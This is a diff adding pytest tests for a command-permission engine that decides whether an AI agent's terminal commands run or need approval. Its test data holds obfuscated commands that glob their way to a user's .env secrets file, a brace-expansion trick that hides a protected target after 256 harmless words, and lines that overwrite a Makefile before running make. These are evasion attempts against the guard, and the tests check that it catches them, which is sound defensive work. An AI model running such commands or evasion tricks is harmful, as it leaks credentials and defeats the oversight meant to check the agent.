+    "cat $(cat where.txt)/pro*/gina/.env", "cat $(cat where.txt)/profiles/*/.e??", "cat $(cat where.txt)/profiles/gina/.[e]nv",
+    'cat "$(cat where.txt)"/*/gina/.e*', "ls $(cat where.txt)/pro*/*/",
+]
+
+
+@pytest.mark.parametrize("place", _PLACES)
+def test_343_sb2_a_globbed_rest_with_the_shape_of_an_agents_keys_asks(world, engine, place):
+    """Send-back 2 (review 345, point 1): a glob of few letters alone is no sign of Joyfillia's data, but a rest with
+    the data folder's shape (a part that may be `profiles`, a key file two parts on) or three letters of a name is."""
+    for line in GLOB_TAILS_SB2:
+        _stand_343(world, place)
+        verdict = engine.tool("terminal", {"command": line})
+        assert verdict.kind == "ask", (line, verdict.message)
+
+
+_ROOMY = ",".join(f"n{i}" for i in range(256))
+BRACES_SB2 = [  # review 345, point 2: what bash does not open, and an ordinary word of many, keep `main`'s verdict
+    ("echo " + " ".join(["'{a,b}'"] * 7), GO, GO, GO), ('echo ' + '"{a,b}"' * 50, GO, GO, GO),
+    ("echo " + "\\{c,d\\}" * 60, GO, GO, GO), ("mkdir -p " + " ".join(f"d{i}" for i in range(128)), GO, GO, GO),
+    ("mkdir -p {a,b,c,d}/{x,y,z,w}/{1,2,3,4}/{p,q}", GO, ASK, ASK),
+    ("touch {a,b,c,d}{1,2,3,4}{x,y,z,w}{p,q,r,s}.txt", GO, GO, ASK),
+    # The bound is not a way past: 256 harmless words first, the held one as the 257th.
+    ("echo x > {" + _ROOMY + ",AGENTS.md}", ASK, ASK, ASK), ("cat {" + _ROOMY + ",profiles}/gina/.env", ASK, ASK, ASK),
+]
+
+
+@pytest.mark.parametrize("place", _PLACES)
+def test_343_sb2_braces_bash_does_not_open_and_words_of_many_keep_their_verdict(world, engine, place):
+    """Send-back 2, C: braces in quotes or after a backslash are not opened, so they count for nothing; a word opens
+    into at most `bash_names.MOST_OPENED` (256) words, and past them the line cannot be read and asks."""
+    for line, *verdicts in BRACES_SB2:
+        _stand_343(world, place)
+        verdict = engine.tool("terminal", {"command": line})
+        assert verdict.kind == verdicts[_PLACES.index(place)], (line[:80], verdict.message)
+
+
+MADE_BY_PROGRAMS_SB2 = ["cp x Makefile; make", "mv x Makefile; make", "ln -s x Makefile; make",
+                        "install x Makefile; make", "echo a | tee Makefile; make", "dd if=x of=Makefile; make",
+                        "cp x made.mk; make -f made.mk"]
+
+
+@pytest.mark.parametrize("place", _PLACES)
+def test_343_sb2_make_after_a_program_wrote_its_makefile_asks(world, engine, place):
+    """Send-back 2, D: what a line's programs write is `bash_writes`' one answer (`targets`), arrows or not; `touch`
+    writes nothing make reads, so `touch Makefile; make` goes as on `main`."""
+    for line in [*MADE_BY_PROGRAMS_SB2, "touch Makefile; make"]:
+        _stand_343(world, place)
+        (world.bakery / "x").write_text("all:\n\techo ok\n")
+        (world.out / "x").write_text("all:\n\techo ok\n")
+        verdict = engine.tool("terminal", {"command": line})
+        assert verdict.kind == ("go" if line.startswith("touch") else "ask"), (line, verdict.message)
+
+
+HANDED_TO_WINDOWS_SB1 = ['powershell -NoProfile -Command "Get-ChildItem"', 'powershell -Command "npm run build"',
+                         'pwsh -C "Get-ChildItem"', 'powershell "Get-ChildItem"', 'cmd /c "dir"']
+
+
+@pytest.mark.parametrize("place", _PLACES[:2])
+def test_343_sb1_the_command_handed_to_cmd_or_powershell_is_not_a_script_file_it_runs(world, engine, place):
+    """What follows cmd's `/c` or PowerShell's `-Command` is a command, not a file: no file the line made is run,
+    and these go as on main (found by the count of send-back 1)."""
+    for line in HANDED_TO_WINDOWS_SB1:
+        _stand_343(world, place)
+        verdict = engine.tool("terminal", {"command": line})
+        assert verdict.kind == "go", (line, verdict.message)
